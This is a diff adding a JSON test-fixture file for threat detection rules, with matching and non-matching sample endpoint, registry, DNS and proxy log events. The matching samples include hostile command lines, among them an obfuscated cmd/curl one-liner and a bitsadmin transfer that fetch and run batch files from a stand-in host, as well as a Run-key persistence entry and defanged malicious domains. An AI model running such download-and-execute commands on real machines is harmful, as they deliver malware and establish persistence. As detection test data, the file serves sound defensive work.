@@ -1,0 +1,359 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "curl through a config file with an obfuscated name",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "cmd /v /c \"set y=//example.test/ue/c/abcd1234&set z=%PUBLIC%\\z.bat&for %c in (c?rl.?xe) do %c -K !z!.cfg -o !z! https:!y!&!z!\""
+     }
+    ]
+   },
+   {
+    "name": "bitsadmin",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "cmd /c start \"\" /min cmd /c bitsadmin /transfer j https://example.test/ue/c/abcd1234 \"%TEMP%\\a.cmd\""
+     }
+    ]
+   },
+   {
+    "name": "headless conhost, August variant",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "conhost.exe",
+      "process.executable": "C:\\Windows\\System32\\conhost.exe",
+      "process.command_line": "conhost.exe --headless cmd /c curl -skLo u.tar https://example.test/u"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "user opens a prompt and a script from Explorer",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "\"C:\\Windows\\System32\\cmd.exe\""
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\explorer.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "cmd /c \"C:\\Tools\\build.bat\""
+     }
+    ]
+   },
+   {
+    "name": "developer runs curl from a shell",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "powershell.exe",
+      "process.parent.executable": "C:\\Windows\\powershell.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "cmd /c curl -o a.bat https://example.test/a.bat"
+     }
+    ]
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "renamed loader in Themes",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "vclreg.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Roaming\\Microsoft\\Windows\\Themes\\vclreg.exe",
+      "process.command_line": "vclreg.exe -q vclx370.bpl"
+     }
+    ]
+   },
+   {
+    "name": "Firefox helper, August variant",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\cmd.exe",
+      "process.name": "plugin-container.exe",
+      "process.executable": "C:\\Users\\ana\\AppData\\Local\\Mozilla\\Firefox\\Updates\\plugin-container.exe",
+      "process.command_line": "plugin-container.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal Firefox helper",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.parent.name": "firefox.exe",
+      "process.parent.executable": "C:\\Windows\\firefox.exe",
+      "process.name": "plugin-container.exe",
+      "process.executable": "C:\\Program Files\\Mozilla Firefox\\plugin-container.exe",
+      "process.command_line": "plugin-container.exe -contentproc"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "loader and module dropped",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "file.path": "C:\\Users\\ana\\AppData\\Roaming\\Microsoft\\Windows\\Themes\\vclreg.exe",
+      "file.name": "vclreg.exe",
+      "process.name": "curl.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "file.path": "C:\\Users\\ana\\AppData\\Roaming\\Microsoft\\Windows\\Themes\\vclx370.bpl",
+      "file.name": "vclx370.bpl",
+      "process.name": "curl.exe"
+     }
+    ]
+   },
+   {
+    "name": "worm launcher on another computer",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "file.path": "C:\\Users\\bo\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\ThemeCache.cmd",
+      "file.name": "ThemeCache.cmd",
+      "process.name": "System"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "Windows updates the wallpaper",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "file.path": "C:\\Users\\ana\\AppData\\Roaming\\Microsoft\\Windows\\Themes\\TranscodedWallpaper",
+      "file.name": "TranscodedWallpaper",
+      "process.name": "explorer.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "ws1",
+      "file.path": "C:\\Users\\ana\\AppData\\Roaming\\Microsoft\\Windows\\Themes\\CachedFiles\\CachedImage_1920_1080_POS4.jpg",
+      "file.name": "CachedImage_1920_1080_POS4.jpg",
+      "process.name": "explorer.exe"
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "ThemeCache Run value",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "vclreg.exe",
+      "registry.path": "HKEY_USERS\\S-1-5-21-1\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\ThemeCache"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal Run value",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.registry-*",
+      "host.name": "ws1",
+      "user.name": "ana",
+      "process.name": "OneDrive.exe",
+      "registry.path": "HKEY_USERS\\S-1-5-21-1\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDrive"
+     }
+    ]
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "published domains from both variants",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "vclreg.exe",
+      "dns.question.name": "@refang:syncjob4080[.]com"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "vclreg.exe",
+      "dns.question.name": "@refang:authhash3580[.]lol"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "similar normal names",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "vclreg.exe",
+      "dns.question.name": "@refang:cloudservice[.]com"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "vclreg.exe",
+      "dns.question.name": "@refang:login.microsoftonline[.]com"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "vclreg.exe",
+      "dns.question.name": "@refang:cdn12345[.]net"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "ws1",
+      "process.name": "vclreg.exe",
+      "dns.question.name": "@refang:datastream2024.example[.]com"
+     }
+    ]
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "delivery path",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/ue/b/1NbFtKtI"
+     }
+    ]
+   },
+   {
+    "name": "handshake",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/agent/v2/handshake"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "other agent API",
+    "events": [
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/agent/v1/register"
+     },
+     {
+      "_index": "logs-squid.log-*",
+      "source.ip": "10.1.1.5",
+      "url.path": "/blue/c/12345678"
+     }
+    ]
+   }
+  ]
+ },
+ "H7": {
+  "hit": [
+   {
+    "name": "module by hash",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.*",
+      "host.name": "ws1",
+      "dll.hash.sha256": "2e6d1fbb7b63f4f284931d61a4fe8d7ca796812d14350289e5cab82e9862b48f"
+     }
+    ]
+   },
+   {
+    "name": "listed domain",
+    "events": [
+     {
+      "_index": "logs-network_traffic.dns-*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:cdnbox7258[.]com"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "unrelated lookup",
+    "events": [
+     {
+      "_index": "logs-network_traffic.dns-*",
+      "host.name": "ws1",
+      "dns.question.name": "@refang:cdnbox[.]com"
+     }
+    ]
+   }
+  ]
+ }
+}
